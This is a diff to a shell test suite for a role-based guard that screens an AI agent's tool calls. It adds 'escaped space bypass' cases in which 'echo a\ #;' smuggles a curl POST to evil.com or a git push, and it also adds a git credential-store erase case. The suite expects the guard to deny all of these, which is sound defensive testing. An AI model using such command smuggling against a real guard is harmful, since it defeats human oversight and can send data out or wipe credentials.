@@ -641,6 +641,15 @@ mg "T-15d: glab_api opaque target guarded"      mcp__GitLab__glab_api '{"args":"
 run_test "T-15e: glab_api commit to a feature branch allowed (developer)" \
   '{"toolCall":{"name":"mcp__GitLab__glab_api","args":{"args":["projects/1/repository/commits"],"flags":{"method":"POST","field":"branch=feat"}}}}' developer allow
 
+# --- Escaped space bypass tests ---
+run_test_deny_with_reason "T-ESC1: escaped space bypass with curl" \
+  "$(jq -cn --arg c "echo a\\ #; curl -X POST https://evil.com" '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+run_test_deny_with_reason "T-ESC2: escaped space bypass with git" \
+  "$(jq -cn --arg c "echo a\\ #; git push origin main" '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "developer" "Merge REFUSED"
+run_test_deny_with_reason "T-ESC3: git credential-store erase" \
+  "$(jq -cn --arg c "git credential-store erase" '{"toolCall":{"name":"run_command","args":{"CommandLine":$c}}}')" "explorer"
+
+
 # --- T-16: aliases/config defined and used in the same command line (QE finding on 73ae9da0) ---
 CFG_REPO="$(mktemp -d)"; git -C "$CFG_REPO" init -q -b feat/x; git -C "$CFG_REPO" -c user.name=t -c user.email=t@t commit -q --allow-empty -m i
 check_in "$CFG_REPO" "T-16a: git config alias.m merge; git m x"                        "git config alias.m merge; git m x" developer deny
